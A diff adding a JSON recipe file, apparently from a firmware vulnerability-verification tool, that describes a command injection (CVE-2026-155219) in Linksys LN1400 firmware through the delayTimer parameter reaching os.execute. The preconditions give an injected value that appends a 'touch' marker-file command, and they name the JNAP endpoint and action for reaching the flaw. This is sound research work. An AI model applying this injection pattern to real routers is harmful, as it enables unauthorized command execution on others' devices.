@@ -1,0 +1,28 @@
+{
+  "schema": "mango.dynamic-trigger-recipes/1",
+  "target": "Linksys LN1400 1.0.14",
+  "provenance": "docs/2026-12-23-LN1400-CVE-2026-155219-JNAP追踪.md",
+  "recipes": [
+    {
+      "id": "linksys-ln1400-lua-delaytimer",
+      "cves": ["CVE-2026-155219"],
+      "match": {"handler": "setup.stopBlinkingNodeLed", "source_param": "delayTimer", "sink": "os.execute"},
+      "transport": "lua",
+      "request": {
+        "method": "lua_call",
+        "target": "require('setup').stopBlinkingNodeLed(sc, {delayTimer='{{value}}'})",
+        "builder": "lua_function"
+      },
+      "evidence": {
+        "type": "marker_file",
+        "path": "/tmp/ln1400_pwn_by_delaytimer",
+        "expect": "added by delayTimer payload or downstream os.execute"
+      },
+      "preconditions": [
+        "chroot + qemu-arm 下 require('setup') 成功；delayTimer='0; touch /tmp/ln1400_pwn_by_delaytimer' 产生 marker，control delayTimer='0' 不产生。",
+        "目前只是函数级动态，不是 JNAP HTTP/auth 端到端；lighttpd/JNAP HTTP 未确认。",
+        "JNAP 线索：/JNAP/，JSON 数组 action=http://linksys.com/jnap/nodes/setup/StopBlinkingNodeLed，request.delayTimer；认证头仍需验证。"
+      ]
+    }
+  ]
+}
